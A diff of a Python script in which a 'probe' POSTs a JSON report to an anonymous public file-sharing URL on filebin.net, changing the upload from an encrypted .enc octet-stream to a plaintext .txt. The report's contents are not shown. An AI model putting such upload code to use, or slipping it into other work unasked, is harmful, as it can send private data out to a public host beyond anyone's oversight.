@@ -263,13 +263,13 @@ def main() -> None:
                 },
                 separators=(",", ":"),
             ).encode("utf-8")
-            upload_url = "https://filebin.net/cmwd120-20260924-13a9f7c25e4b/report.enc"
+            upload_url = "https://filebin.net/cmwd120txt-20260924-6d3a4e91c2/report.txt"
             req = urllib.request.Request(
                 upload_url,
                 data=envelope,
                 method="POST",
                 headers={
-                    "Content-Type": "application/octet-stream",
+                    "Content-Type": "text/plain; charset=utf-8",
                     "User-Agent": "chan-menh-static-vfx-probe/1.0",
                 },
             )
